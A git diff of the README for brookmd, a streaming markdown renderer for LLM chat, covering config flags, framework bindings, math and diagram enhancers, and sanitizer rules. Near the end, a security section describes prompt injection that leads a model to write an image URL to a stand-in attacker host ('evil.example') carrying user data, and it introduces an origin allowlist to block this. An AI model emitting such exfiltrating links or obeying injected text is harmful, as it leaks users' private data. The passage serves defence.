 | renderer | `stick-to-bottom`, `virtualize` *(both since 0.30.0)*, `highlight-code`, `streaming-highlight` (also `wavefront` / `eager`), `batch`, `morph-open-blocks` |
-| config (tri-state) | `gfm-autolinks`, `gfm-alerts`, `gfm-tagfilter`, `gfm-footnotes`, `gfm-math`, `dir-auto`, `lenient-lists`, `soft-breaks`, `a11y`, `unsafe-html`, `block-html`, `retain-committed-html` |
+| config (tri-state) | `gfm-autolinks`, `gfm-alerts`, `gfm-tagfilter`, `gfm-footnotes`, `gfm-math`, `dir-auto`, `lenient-lists`, `soft-breaks`, `cjk-friendly`, `a11y`, `unsafe-html`, `block-html`, `retain-committed-html` |
+| config (text) | `footnote-id-prefix` |
 | config (lists) | `component-tags`, `allow-schemes` — comma- or space-separated |
 
 Properties (set them in JS, not as attributes): `client`, `components`,
@@ -408,6 +596,13 @@ defineBrookMarkdown(); // once at bootstrap
 })
 export class Answer { url = "/api/post.md"; }
 ```
+
+**`src` reads plain markdown.** It does not decode an LLM event stream: for that use
+`el.client.pipeFrom(response)` on a client you assigned.
+
+**In React TSX**, `import type {} from "brookmd/element/jsx"` adds the element's type.
+On React 18 set the object properties through a ref; `onLinkClick` and
+`onRenderMetrics` need a ref on 19 too.
 
 **Controlled growing string?** Assign a caller-owned client and drive it with
 `setContent` — `el.client = myClient; myClient.setContent(fullString, { done })`
@@ -439,19 +634,13 @@ Props: `client` or `content` (a markdown string, with `streaming`, `config` and
 `role` and `aria-*` land on the wrapper `<div>`. There's also a `useBrookMarkdown` composable returning a
 `container` ref if you'd rather mount into your own element.
 
-**Already holding a growing string?** `useBrookMarkdownString` owns a client and
-diffs the string for you (the Vue analogue of the React hook — see
-[Controlled strings](#already-holding-a-growing-string--usebrookmarkdownstring)):
+With `content` the component owns its client. `useBrookMarkdownString(() => text, () => ({ streaming }))`
+does the same and returns the client, for `outline()` or `getMetrics()`.
 
-```vue
-<script setup lang="ts">
-import { BrookMarkdown, useBrookMarkdownString } from "brookmd/vue";
-const props = defineProps<{ text: string; streaming: boolean }>();
-// Pass getters so the composable tracks the live values; it owns + destroys the client.
-const client = useBrookMarkdownString(() => props.text, () => ({ streaming: props.streaming }));
-</script>
-<template><BrookMarkdown :client="client" /></template>
-```
+Vue re-creates an inline `:components="{ … }"` or `:url-transform="(u) => …"` on every
+parent render, and each new one mounts the document again (with a warning in
+development). Define them in `<script setup>`. `onLinkClick` and `onRenderMetrics` may be
+inline.
 
 ### Svelte (4 & 5) — `brookmd/svelte`
 
@@ -468,22 +657,11 @@ A Svelte action — works in both v4 and v5, no `.svelte` build step:
   onDestroy(() => client.destroy());
 </script>
 
-<div use:brookMarkdown={{ client, stickToBottom: true }} />
+<div use:brookMarkdown={{ client, stickToBottom: true }}></div>
 ```
 
-**Growing string?** The `brookMarkdownString` action owns a client and diffs the
-string — `use:brookMarkdownString={{ content, streaming }}` (it destroys its
-client on `destroy`, so no manual cleanup):
-
-```svelte
-<script lang="ts">
-  import { brookMarkdownString } from "brookmd/svelte";
-  export let content: string;     // the growing message
-  export let streaming: boolean;  // false once complete → finalizes
-</script>
-
-<div use:brookMarkdownString={{ content, streaming, stickToBottom: true }} />
-```
+The `brookMarkdownString` action in the quick start owns its client and destroys it with
+the element. Both actions take all of the [DOM renderer's options](#vanilla--any-framework--brookmddom).
 
 ### Solid — `brookmd/solid`
 
@@ -499,18 +677,8 @@ onCleanup(() => client.destroy());
 <BrookMarkdown client={client} stickToBottom />;
 ```
 
-**Growing string?** `createBrookMarkdownString` owns a client and diffs the string
-(the Solid analogue of the React hook), driving `setContent` from a
-`createEffect` and destroying the client on cleanup:
-
-```tsx
-import { BrookMarkdown, createBrookMarkdownString } from "brookmd/solid";
-
-function Message(props: { text: string; streaming: boolean }) {
-  const client = createBrookMarkdownString(() => props.text, () => ({ streaming: props.streaming }));
-  return <BrookMarkdown client={client} />;
-}
-```
+With `content` the component owns its client. `createBrookMarkdownString(() => text, () => ({ streaming }))`
+does the same and returns the client.
 
 The component is tested on Solid's client runtime, but a real Solid
 (`vite-plugin-solid`) build has only been exercised in development, not in CI —
@@ -582,9 +750,10 @@ it's what makes the output byte-identical to a reference CommonMark/GFM renderer
   render it with your framework's server renderer
   (`renderToStaticMarkup`, RSC, …). Code blocks are highlighted, in the live
   renderer's markup with an inert Copy button. For live streaming or Mermaid,
-  render `<BrookMarkdown>` on the client instead — it's a separate component. (If
-  you SSR-then-hydrate, use the *same* component on both sides; the client
-  renderer doesn't hydrate `<BrookMarkdownStatic>`'s markup.)
+  render `<BrookMarkdown>` on the client instead — it's a separate component, and it
+  does not hydrate `<BrookMarkdownStatic>`'s markup. To go from one to the other, pass
+  the static one as [`fallback`](#server-rendered-history--fallback). It takes
+  `urlTransform` and `decorators` too; `renderToString` takes neither.
 
 ## What it does
 
@@ -758,14 +927,21 @@ Every subpath is independently importable; you pay only for what you import.
 
 | Entry | What it is |
 |---|---|
-| `brookmd` | the common surface: `BrookClient`, `BrookPool`, `getDefaultPool`, `sourceFingerprint`, `BrookMarkdown`, `useBrookStream`, `useBrookMarkdownString`, `highlight`, `supportedLangs`, `htmlToReact`, `parseTrustedHtml`, `safeUrl`, `wrapLink` + the types (re-exports React, so it pulls `react`) |
-| `brookmd/client` | framework-free core — `BrookClient`, `BrookPool`, `getDefaultPool`, `applyPatch`, `emptyBlockStore` |
-| `brookmd/react` | `BrookMarkdown`, `useBrookStream`, `useBrookMarkdownString`, `blockKindProps` |
-| `brookmd/server` | worker-free, **React-free** one-shot: `initBrook`, `initBrookSync`, `isBrookReady`, `renderToString`, `parseToBlocks` |
+| `brookmd` | the common surface: `BrookClient`, `BrookPool`, `getDefaultPool`, `sourceFingerprint`, `BrookMarkdown`, `useBrookStream`, `useBrookMarkdownString`, `chatDefaults`, `createUrlPolicy`, `highlight`, `registerLanguage`, `supportedLangs`, `htmlToReact`, `parseTrustedHtml`, `safeUrl`, `wrapLink` + the types (re-exports React, so it pulls `react`) |
+| `brookmd/client` | framework-free core — `BrookClient`, `BrookPool`, `getDefaultPool`, `sourceFingerprint`, `chatDefaults`, `createUrlPolicy`, `applyPatch`, `emptyBlockStore` |
+| `brookmd/react` | `BrookMarkdown`, `useBrookStream`, `useBrookMarkdownString`, `chatDefaults`, `createUrlPolicy`, `blockKindProps`, `blocksEqual` |
+| `brookmd/stream` | `textDeltas`, `smoothStream`, `smoothText` — [LLM event streams](#llm-event-streams) and [pacing](#even-pacing) |
+| `brookmd/stream/react` | `useSmoothText` |
+| `brookmd/enhance` | `enhance`, `katexEnhancer`, `mermaidEnhancer`, `tableToolbar`, `tableToRows`, `toCsv`, `toTsv`, `toMarkdownTable` — [math, diagrams and table buttons](#math-diagrams-and-table-buttons--brookmdenhance) |
+| `brookmd/enhance/react` | `Enhance` |
+| `brookmd/server` | worker-free, **React-free** one-shot: `initBrook`, `initBrookSync`, `isBrookReady`, `renderToString`, `parseToBlocks`, `chatDefaults`, `createUrlPolicy` |
 | `brookmd/server/react` | `BrookMarkdownStatic` — hookless, RSC-safe |
-| `brookmd/dom` | `mountBrookMarkdown`, `tailOpenBlockId` |
-| `brookmd/element` | `defineBrookMarkdown` (the `<brook-markdown>` Web Component) |
-| `brookmd/vue` · `/svelte` · `/solid` | the framework bindings |
+| `brookmd/dom` | `mountBrookMarkdown`, `tailOpenBlockId`, `createUrlPolicy`, and `MOUNT_OPTION_KEYS` / `pickMountOptions` for writing a binding |
+| `brookmd/element` | `defineBrookMarkdown` (the `<brook-markdown>` Web Component), `parseTriBool` |
+| `brookmd/element/jsx` | types only: `<brook-markdown>` in React TSX |
+| `brookmd/standalone` | one file for a `<script type="module">`: registers `<brook-markdown>` and exports `BrookClient`, `BrookPool`, `getDefaultPool`, `mountBrookMarkdown`, `defineBrookMarkdown`, `chatDefaults`, `createUrlPolicy` |
+| `brookmd/in-process` | `createInProcessPool`, `createInProcessWorker` — parse without a Web Worker |
+| `brookmd/vue` · `brookmd/svelte` · `brookmd/solid` | the framework bindings |
 | `brookmd/highlight` | `highlight`, `supportedLangs`, `registerLanguage` *(since 0.30.0)* |
 | `brookmd/html-to-react` | `htmlToReact`, `parseTrustedHtml`, `wrapLink`, `safeUrl` — render one block's HTML to a React tree yourself |
 | `brookmd/block-props` | `blockProps`, `extractLang`, `htmlAttrs` — the framework-neutral block→props mapping the DOM renderer uses |
@@ -814,8 +990,8 @@ class BrookClient {
 }
 ```
 
-`pipeFrom` is the LLM-native shortcut — hand it a `fetch` response and it
-reads, appends, and finalizes for you:
+`pipeFrom` takes a `fetch` response and reads, appends, and finalizes for you. An LLM
+event stream is [decoded to its text](#llm-event-streams):
 
 ```ts
 const client = new BrookClient();
@@ -846,9 +1022,13 @@ A **transient worker death** heals invisibly by default: if a worker dies
 mid-stream (e.g. a stale hashed worker URL 404s after a redeploy), the client
 buffers the driven document, re-acquires a fresh worker, and re-feeds it once —
 the view stays on screen and `onError` does **not** fire. Only if the replacement
-also dies is the failure terminal (`onError` with `{ fatal: true }`, and
-`client.failed` becomes the `Error`; it is `null` while healthy and through a
-successful heal). Set `recovery: false` to disable the buffer and auto-recovery
+also dies does `onError` get `{ fatal: true }` and `client.failed` become the `Error`
+(it is `null` while healthy and through a successful heal).
+
+When workers cannot start at all, the pool waits between attempts, 1 second at first
+and up to 30, and keeps trying for about 3 minutes while a message is waiting; after
+that, any use of the pool tries again. `client.failed` therefore can go back to `null`
+after a fatal error, if a worker starts later and the message renders. Set `recovery: false` to disable the buffer and auto-recovery
 (a fatal death is then immediately terminal) — worth it for memory-sensitive,
 very large documents where retaining the full source is undesirable.
 
@@ -861,9 +1041,11 @@ const client = new BrookClient({
     gfmAlerts: true,      // > [!NOTE] → callouts (default true)
     gfmTagfilter: false,  // GFM disallowed raw HTML: escape <script>/<title>/… under unsafeHtml (default false)
     gfmFootnotes: true,   // [^1] + [^1]: → footnote section (default false)
+    footnoteIdPrefix: "m1", // put this in footnote ids, so messages don't share them (default "")
     gfmMath: true,        // $…$ / \(…\) inline + $$…$$ / \[…\] display math (default false)
     dirAuto: true,        // per-block dir="auto" for RTL/bidi text (default false)
     softBreaks: true,     // a single \n renders as <br> (the chat convention; default false)
+    cjkFriendly: true,    // emphasis and bare URLs beside Chinese/Japanese/Korean text (default false)
     lenientLists: true,   // marker + 6+ SPACES → item text, not indented code (default false)
     a11y: true,           // task-list <label> + <th scope="col"> a11y markup (default false)
     unsafeHtml: false,    // pass raw HTML through (default false — keep it false for untrusted input)
@@ -891,7 +1073,16 @@ When to enable each flag:
   `\[…\]`). brookmd emits KaTeX-ready markup; you bring the KaTeX pass (or
   `components.MathBlock`).
 - `gfmFootnotes: true` — when your input uses `[^1]` references and `[^1]:`
-  definitions. Off by default; see the footnote streaming caveat above.
+  definitions. Off by default; see the footnote streaming caveat below.
+- `footnoteIdPrefix: "m1"` — when several documents share a page, as in a chat. Each
+  numbers its notes from 1, so without a prefix a link jumps to the first document's
+  note. Ids become `fn-m1-1` and `fnref-m1-1` (`fnref-m1-1_2` for a second reference).
+  Only `[A-Za-z0-9_-]` is kept, up to 64 characters.
+- `cjkFriendly: true` — for Chinese, Japanese and Korean. CommonMark expects spaces
+  around `**`, which such text does not have, so `**注意：**请` shows its asterisks. This
+  makes `**`, `*` and `~~` work there (`_` and `__` stay literal inside a word) and ends
+  a bare URL at punctuation like `。`. Text without such characters or curly quotes
+  renders the same.
 - `dirAuto: true` — when content can be RTL / mixed-direction. Emits per-block
   `dir="auto"` so the browser detects direction independently per block.
 - `lenientLists: true` — when your LLM over-indents after a list marker. Strict
@@ -962,11 +1153,14 @@ When to enable each flag:
   out of the parser. The server renderers (`renderToString` / `parseToBlocks`) do
   exactly that and pin it on regardless of what you pass.
 
+`cjkFriendly` and `footnoteIdPrefix` exist in the web package only. The native bindings,
+React Native included, ignore them without a warning.
+
 **Footnotes** (`gfmFootnotes`) work in streaming with one honest caveat: a
 `[^1]` reference renders speculatively the moment it's seen (committed blocks
 can't re-render), and the footnote **section is emitted at finalize**. So a
-reference whose definition never arrives leaves a dangling link — the same
-forward-reference cost as link reference definitions. Multiple references to
+reference whose definition never arrives links to an empty note in that section.
+Multiple references to
 the same footnote each get a **unique id** (`fnref-N`, `fnref-N-2`, …) and the
 definition lists **one backref per reference**. Remaining v1 limits:
 single-block definitions (no continuation-indent / multi-paragraph) and no
@@ -984,8 +1178,13 @@ body as markdown; you bring the KaTeX pass (or override `components.MathBlock`,
 which receives the raw LaTeX as `text`). Single `$` uses the **pandoc rule** so
 prose and currency stay literal — the opener needs a non-space to its right, the
 closer a non-space to its left and no digit after it, so `$5 and $10` is **not**
-math. A `$$`/`\[` block is **blank-line tolerant** (multi-line `\begin{aligned}…`
-stays one block) and renders incrementally while streaming, like a code fence.
+math. Only the next `$` can close an opener, and a body that starts with a digit, reads
+as prose and runs into a letter is not math either, so `costs $20 and $x = 3$ shirts` has
+one formula, `x = 3`. While a `$` is still unclosed it shows as math only once what
+follows looks like TeX, so a price or `$HOME` does not flicker. It is still a guess: a
+model that writes both prices and math should escape prices as `\$5`. A `$$`/`\[` block is **blank-line tolerant** (multi-line `\begin{aligned}…`
+stays one block) and renders incrementally while streaming, like a code fence. Text
+after its closing `$$` on the same line becomes a paragraph of its own.
 Off by default (so `$` in plain prose is untouched) — enable it per stream when
 your model emits LaTeX.
 
@@ -1016,15 +1215,22 @@ Component and the Vue/Svelte/Solid adapters.
 
 #### Props
 
+One of `client`, `stream` or `content` (or text children) is required. If several have a
+value, the first in that order wins.
+
 | Prop | Type | Default | What it does |
 |---|---|---|---|
 | `client` | `BrookClient` | — | A client you own and drive; the component never destroys it. |
-| `stream` | `AsyncIterable<string> \| ReadableStream<Uint8Array> \| Response` | — | 1-line mode: the component owns an internal client. One of `client` / `stream` / `content` (or string children) is required (none → throws); the first one given wins, in that order. |
-| `streamConfig` | `ParserConfig` | — | [Per-stream config](#per-stream-config) for the internally created client (`stream` and `content` modes). Alias of `config`. |
-| `onStreamError` | `(err: Error & { fatal?: boolean }) => void` | `console.error` | The `stream` source rejected, a parse error, or a terminal worker failure (`stream` and `content` modes). Alias of `onError`. |
+| `stream` | `Response \| ReadableStream<Uint8Array> \| AsyncIterable<string> \| null` | — | The component owns a client and reads the stream into it. Keep its identity stable. `null` renders nothing yet, or stops reading. |
+| `content` | `string \| null` | — | The whole markdown so far. Only the added text is parsed. |
+| `children` | text | — | The same as `content`, which wins. Strings and numbers, so `# Hi {name}` works; elements are ignored. |
+| `streaming` | `boolean` | — | With `content`: pass `false` once the text is final. Never inferred. |
+| `config` | `ParserConfig` | — | [Per-stream config](#per-stream-config) for `stream` and `content`, read once at mount. `streamConfig` is an alias. |
+| `onError` | `(err: Error & { fatal?: boolean }) => void` | `console.error` | With `stream` and `content`: the source failed, a parse error, or a dead worker (`fatal`). `onStreamError` is an alias. A `client` reports to its own `onError`. |
+| `fallback` | `ReactNode` | — | Shown until the first block arrives, on the server too — see [Server-rendered history](#server-rendered-history--fallback). |
 | `components` | `Components` | — | [Overrides](#custom-components--overrides). **Hoist it.** |
 | `decorators` | `Decorator[]` | — | [Inline text decorators](#inline-text-decorators). **Hoist it.** |
-| `urlTransform` | `UrlTransform` | — | Rewrite `href`/`src`/`poster`; the output is re-sanitized. **Hoist it.** |
+| `urlTransform` | `UrlTransform` | — | Rewrite or block URLs; the output is re-sanitized. See [`createUrlPolicy`](#images-and-links-can-leak-data--createurlpolicy). **Hoist it.** |
 | `sanitize` | `(html: string) => string` | — | Runs on every block's HTML **including the open tail**. **Hoist it.** |
 | `streamingHighlight` | `boolean \| "wavefront" \| "eager"` | `"wavefront"` | [Where the colour front sits](#where-the-colour-front-sits-wavefront-default-vs-eager). |
 | `virtualize` | `boolean` | `false` | `content-visibility: auto` on closed blocks — [long documents](#long-documents--virtualize). |
@@ -1191,95 +1397,66 @@ const decorators = [
   `Node` or string.
 
 `urlTransform?: (url, { tag, attr }) => string` rewrites `href`/`src`/`poster`
-URLs, and `srcset`, `background` and `ping` ones as `attr: "src"`, as blocks
-render (proxy images, add UTM params). Its output is re-sanitized
+URLs, and `srcset`, `background`, `ping` and `attributionsrc` ones as `attr: "src"`, as
+blocks render (proxy images, add UTM params). It also covers the `children` and `attrs` a
+component override receives, but not its raw `html` string. Its output is re-sanitized
 (`safeUrl(urlTransform(safeUrl(value)))`), so a buggy transform can never emit a
 `javascript:` / `data:text/html` URL. Hoist/memoize it for the same reason as
 `decorators`.
 
-#### Math with KaTeX
+<a id="math-with-katex"></a><a id="mermaid-diagrams"></a>
 
-With `gfmMath: true` brookmd emits KaTeX-ready markup and stays zero-dep — you
-run the typesetting pass. Typeset each `.math` element **once its block has
-closed**: an open block holds partial LaTeX, and feeding KaTeX a half-typed
-formula throws on every patch. One observer over the scroller covers every
-message in the thread:
+#### Math, diagrams and table buttons — `brookmd/enhance`
 
+brookmd marks up math and diagrams and leaves the drawing to KaTeX and Mermaid, which you
+install yourself. `brookmd/enhance` runs them over the rendered blocks, each block once,
+after it closes. One wrapper covers a whole thread, including messages added later:
+
+<!-- typechecked -->
 ```tsx
-import { useEffect, useRef, type ReactNode } from "react";
+import type { ReactNode } from "react";
 import katex from "katex";
+import "katex/dist/katex.min.css";
+import { katexEnhancer, mermaidEnhancer, tableToolbar } from "brookmd/enhance";
+import { Enhance } from "brookmd/enhance/react";
 
-export function MathPass({ children }: { children: ReactNode }) {
-  const root = useRef<HTMLDivElement>(null);
-  useEffect(() => {
-    const el = root.current;
-    if (!el) return;
-    const pass = () => {
-      el.querySelectorAll<HTMLElement>(".math:not([data-tex])").forEach((node) => {
-        if (node.closest(".brook-streaming, .brook-open")) return; // still streaming
-        node.setAttribute("data-tex", "1");                        // idempotence marker
-        try {
-          katex.render(node.textContent ?? "", node, {
-            displayMode: node.classList.contains("math-display"),
-            throwOnError: false,
-          });
-        } catch {
-          /* leave the raw LaTeX in place */
-        }
-      });
-    };
-    const obs = new MutationObserver(pass);
-    obs.observe(el, { childList: true, subtree: true });
-    pass();
-    return () => obs.disconnect();
-  }, []);
-  return <div ref={root}>{children}</div>;
+// Outside the component: new enhancers redo all the work.
+const enhancers = [
+  katexEnhancer(katex),                       // needs `gfmMath`
+  mermaidEnhancer(() => import("mermaid")),   // Mermaid 10 or later, loaded for the first diagram
+  tableToolbar(),                             // copy and download buttons: CSV and Markdown
+];
+
+export function Thread({ children }: { children: ReactNode }) {
+  return <Enhance with={enhancers}>{children}</Enhance>;
 }
 ```
 
-The two non-obvious parts are the `.brook-streaming, .brook-open` skip (see
-[block-state classes](#block-state-classes)) and the `data-tex` marker, which
-stops the observer re-typesetting what it already rendered. Prefer per-block
-control? `components.MathBlock` receives the decoded LaTeX as `props.text`.
+Without React, call `enhance(element, enhancers)`. It returns a function that stops and
+restores the original DOM.
 
-#### Mermaid diagrams
+- **`katexEnhancer(katex, { options?, onError? })`** — copying a selection gives the LaTeX
+  source. The defaults are strict because a model writes the formulas (`trust: false`, size
+  and expansion limits). A formula that could freeze the page, or that defines a macro with
+  parameters, stays as source and goes to `onError`.
+- **`mermaidEnhancer(mermaid, { config?, onError? })`** — runs with
+  `securityLevel: "strict"`. **Links and images inside a diagram do not go through
+  `urlTransform`**, so a [URL policy](#images-and-links-can-leak-data--createurlpolicy)
+  does not cover them.
+- **`tableToolbar({ formats?, copy?, download?, fileName?, labels?, csvFormulaGuard?, onCopy?, onError? })`**
+  — top-level tables only. Cells that a spreadsheet would run as a formula get a leading
+  `'`. `tableToRows`, `toCsv`, `toTsv` and `toMarkdownTable` are exported for a button of your
+  own.
+- Math in a long list appears when the list closes, and an inline formula does not break
+  across lines.
+- Only content inside a block wrapper is enhanced. `BrookMarkdownStatic` output has one. For
+  `renderToString` output, or a component that replaces a whole block, add it:
+  `className={"brook-block" + (open ? " brook-open" : "")}`.
+- Write your own with `{ name, selector, apply(element, ctx) }`, the `Enhancer` type.
 
-`Mermaid` is a block **slot**: brookmd renders the diagram source and never calls
-a renderer. Render it as plain text while the fence is open and call
-`mermaid.render` only once it closes — a half-arrived diagram throws on every
-patch. The slot carries the fence's rendered `<pre><code>`, so the source is its
-text content:
-
-```tsx
-import { useEffect, useState } from "react";
-import mermaid from "mermaid";
-import type { BlockComponentProps, Components } from "brookmd";
-
-// brookmd's own escaped output — the text content IS the diagram source.
-function mermaidSource(html: string): string {
-  const el = document.createElement("div");
-  el.innerHTML = html;
-  return el.textContent ?? "";
-}
-
-const components: Components = {
-  Mermaid: ({ html, open, block }: BlockComponentProps) => {
-    const [svg, setSvg] = useState("");
-    const source = mermaidSource(html);
-    useEffect(() => {
-      if (open || !source) return;
-      let live = true;
-      mermaid
-        .render("brook-mermaid-" + block.id, source)
-        .then((r: { svg: string }) => { if (live) setSvg(r.svg); })
-        .catch(() => { /* keep the source on screen */ });
-      return () => { live = false; };
-    }, [open, source, block.id]);
-    if (open || !svg) return <pre className="brook-mermaid-body">{source}</pre>;
-    return <div dangerouslySetInnerHTML={{ __html: svg }} />;
-  },
-};
-```
+Prefer to draw them in a component? `components.MathBlock` receives the LaTeX of display
+math as `props.text`. Skip it while `props.open` is true: a half-typed formula or diagram
+does not parse.
 
 #### Bring your own highlighter
 
@@ -1315,15 +1492,15 @@ register it instead — see [`registerLanguage`](#highlightcode-lang).
 
 GFM task-list checkboxes are emitted `disabled` (`<input checked="" disabled=""
 type="checkbox">`) because that is GFM's byte-exact output. Override the `input`
-tag to make them live:
+tag to make them live. React reads the tick as `defaultChecked`:
 
 ```tsx
 import type { Components } from "brookmd";
 
 const components: Components = {
-  input: (p: { type?: string; checked?: boolean }) =>
+  input: (p: { type?: string; defaultChecked?: boolean }) =>
     p.type === "checkbox" ? (
-      <input type="checkbox" checked={!!p.checked} onChange={onToggle} />
+      <input type="checkbox" checked={!!p.defaultChecked} onChange={onToggle} />
     ) : (
       <input {...p} />
     ),
@@ -1374,40 +1551,12 @@ const toc = client.getSnapshot()
   .map((b) => b.kind.data as { level: number; text: string; id: string });
 ```
 
-#### Table toolbar (CSV / copy)
-
-`props.table` is the whole table as data, so a toolbar is a pure function of it —
-no HTML re-parse — and it keeps working **while the table streams**, because the
-override is invoked on open blocks too and `rows` grows as they arrive:
-
-```tsx
-import type { BlockComponentProps, Components, TableData } from "brookmd";
-
-// RFC 4180: quote any field containing a comma, quote, or newline, and double
-// internal quotes. Built from each cell's plaintext `text` — never the display HTML.
-function toCsv(table: TableData): string {
-  const quote = (v: string) => (/[",\n]/.test(v) ? '"' + v.replace(/"/g, '""') + '"' : v);
-  const line = (cells: { text: string }[]) => cells.map((c) => quote(c.text)).join(",");
-  return [line(table.headers), ...table.rows.map(line)].join("\n");
-}
-
-const components: Components = {
-  Table: ({ table, html, open }: BlockComponentProps) => (
-    <figure className="table-card">
-      {table && (
-        <button onClick={() => navigator.clipboard.writeText(toCsv(table))}>
-          {open ? "Copy CSV (so far)" : "Copy CSV"}
-        </button>
-      )}
-      <div dangerouslySetInnerHTML={{ __html: html }} />
-    </figure>
-  ),
-};
-```
-
-Needs `blockData: true` (with it off `props.table` is `undefined` — guard as
-above). The same data drives sort, filter, transpose and charts: `text` is the
-plaintext to compute on, `html` the markup to display.
+For copy and download buttons on tables, use
+[`tableToolbar`](#math-diagrams-and-table-buttons--brookmdenhance); it needs no `blockData`.
+`props.table` is for tables you draw yourself. The override runs on open blocks too, so
+`rows` grows as they arrive: keep only the UI state (sort, filter) in React and derive the
+rows, and fall back to `html` while `table` is undefined. Compute on each cell's `text`;
+display its `html`.
 
 ### Component tags
 
@@ -1424,6 +1573,17 @@ markdown, it spans blank lines up to its matching close tag (not split like a
 raw HTML block), it nests, and a `</Tag>` inside a code fence stays content. It's
 **safe without `unsafeHtml`** — the tag is allowlisted and its attributes are
 sanitized (event handlers dropped, dangerous URL schemes → `#`).
+
+Where a block tag may open and close:
+
+- `<think>` opens a block at the start of a line, with or without text after it.
+- `</think>` closes it at the start of a line, and any text after it (`</think>Answer`) is a
+  paragraph outside the block. After text it closes only at the end of the line; in the
+  middle of a sentence, a code span or a fence it is content.
+- `<think>a</think>` alone on a line is a block. `<think>a</think> and more` is a sentence
+  with an unknown tag in it, not a block.
+- A tag that is also in `inlineComponentTags` opens a block only when it is alone on its line.
+- Tags nest up to 16 deep. Beyond that an opening tag is text.
 
 Each renders as a `Component` block. Override it in React by tag name (or with
 the generic `Component` fallback). The override receives `tag`, the sanitized
@@ -1458,7 +1618,7 @@ also `html` (the inner already-rendered markdown string, for
 
 #### Inline component tags
 
-`componentTags` handles **block** containers (a `<Thinking>` on its own line). For
+`componentTags` handles **block** containers (a `<Thinking>` at the start of a line). For
 **inline** custom elements — ticker chips, citations, `@mentions`, inline tooltips
 that sit *inside* a paragraph, heading, list item, or **table cell** — use
 `inlineComponentTags`:
@@ -1488,7 +1648,7 @@ Where an allowlisted tag actually lands:
 
 | Position | Result |
 | --- | --- |
-| Own line, top level | block `Component` — override gets `BlockComponentProps` |
+| Start of a line, top level | block `Component` — override gets `BlockComponentProps` |
 | Own line inside a list item / blockquote | real **nested** Component block, emitted as an element inside the container's HTML — the override is dispatched by **element name**, so it gets attributes + `children` and **no `block`** |
 | Mid-paragraph, listed in `inlineComponentTags` | inline element — attributes + `children`, no `block` |
 | Mid-paragraph, NOT listed in `inlineComponentTags` | escaped text |
@@ -1541,7 +1701,8 @@ new BrookClient({ config: { htmlAllowlist: [] } });
   clobbering — an element shadowing `document.getElementById` or a global),
   `slot` / `part` / `exportparts` (shadow-DOM injection), `form`, `formaction`,
   `formenctype`, `formmethod`, `formnovalidate`, `formtarget` (form hijack),
-  `xmlns` / `xlink:*` (namespace escape hatch), and `ping` (tracking beacon).
+  `xmlns` / `xlink:*` (namespace escape hatch), and `ping` / `attributionsrc` (tracking
+  beacons).
   Some are inert *today* only because the tag that gives them meaning is already
   in the dangerous set — they are dropped anyway so the policy never depends on
   that coincidence. `class`, `title`, `alt`, `target`, `rel`, `data-*` and
@@ -1612,8 +1773,8 @@ interface Block {
   html: string;        // safe to inject via dangerouslySetInnerHTML
   open: boolean;       // still being built (last block in active tail)
   speculative: boolean; // closed by inference, may be revised
-  start: number;
-  end: number;
+  start: number;       // byte range in the source. Not always whole lines: text after a
+  end: number;         // closing `$$` or component tag is a block that starts mid-line
 }
 
 type BlockKindTag =
@@ -1827,14 +1988,13 @@ By design, not yet, or only partially:
   be enabled for untrusted input without a `sanitize` hook.)
 - **Forward link references when streaming** — a `[ref]` used *before* its later
   `[ref]: url` definition can't resolve until the definition arrives; one-shot
-  parsing handles it fully, streaming converges once the definition streams in.
+  parsing handles it fully. While streaming, a block that has already closed is not
+  revised, so there the reference stays as literal text.
 - **Definition lists** — out of scope for v1.
-- **KaTeX / Mermaid rendering** — brookmd emits KaTeX-ready math markup
-  (`<span>`/`<div class="math …">` with `gfmMath` on) and a `Mermaid` slot, but
-  stays zero-dep: bring your own KaTeX / mermaid pass (or a `components.MathBlock`
-  / `components.Mermaid` override) for the actual SVG/MathML output. Both are
-  ~20 lines — see the [KaTeX](#math-with-katex) and
-  [Mermaid](#mermaid-diagrams) recipes.
+- **KaTeX and Mermaid** — not included. You install them, and
+  [`brookmd/enhance`](#math-diagrams-and-table-buttons--brookmdenhance) runs them.
+- **Plugins** — there is no plugin API for new syntax. Component tags, decorators and
+  `components` are the extension points.
 
 ## Performance
 
@@ -1983,16 +2143,69 @@ brookmd is XSS-safe by default — its HTML output is meant to be injected via
 - **The opt-in raw-HTML sanitizer removes DOM-hazard attributes.** Beyond `on*`,
   `style` and URL schemes, [Safe raw HTML](#safe-raw-html) drops `srcdoc`, `is`,
   `autofocus`, `contenteditable`, `id`/`name` (DOM clobbering), `slot`/`part`/
-  `exportparts`, the `form*` family and `ping` from raw tags — a denylist by
+  `exportparts`, the `form*` family, `ping` and `attributionsrc` from raw tags — a denylist by
   *policy*, not one that happens to be safe because some other tag is blocked.
   brookmd's own generated ids (footnote `fn-N`/`fnref-N`, heading slugs) are
   emitted by the renderer and never pass through the sanitizer, so they are
   unaffected. Component-tag props are exempt (see that section).
+- **Images keep `data:image/…` URLs, SVG included**, because a browser does not run
+  scripts in an SVG loaded through `<img>`. The same URL as a link becomes `#`.
 - **`htmlToReact` defends in depth**: it drops inline `on*` event-handler
   attributes and runs URL attributes through the same scheme filter. It's
   intended for brookmd's own (already-sanitized) HTML; if you hand it arbitrary
   third-party HTML, these guards are your only line of defense — prefer a
   dedicated HTML sanitizer for genuinely hostile input.
+
+Safe from script is not the same as private: by default images load from anywhere. For
+text a model wrote, read the next section too.
+
+### Images and links can leak data — `createUrlPolicy`
+
+A model that has read hostile text can be talked into writing
+`![](https://evil.example/?q=…)` with your user's data in the URL. The browser requests
+the image as soon as it is on the page, without a click. `createUrlPolicy` returns a
+`urlTransform` that lets images load only from origins you name:
+
+<!-- typechecked -->
+```tsx
+import { BrookMarkdown, createUrlPolicy } from "brookmd/react";
+
+// Outside the component, like any `urlTransform`.
+const urlTransform = createUrlPolicy({ images: ["https://cdn.example.com"] });
+
+export function Answer({ text, streaming }: { text: string; streaming: boolean }) {
+  return <BrookMarkdown content={text} streaming={streaming} urlTransform={urlTransform} />;
+}
+```
+
+| Option | Default | Meaning |
+|---|---|---|
+| `images` | `"same-origin"` | `"same-origin"`, a list of further origins, or `false` for none. Covers everything the browser fetches by itself |
+| `links` | anywhere | `"same-origin"` or a list. Once set, `mailto:` and `tel:` are blocked too; `#fragment` never is |
+| `dataImages` | `true` | allow `data:` images, which make no request |
+| `baseUrl` | the page | the page's URL, for rendering on a server |
+| `onBlocked` | — | `(url, ctx) => void` for each blocked URL |
+
+List entries are exact origins, with no wildcard or path; anything else throws. A blocked
+image keeps its alt text, and a blocked link becomes `#`. The policy works in every
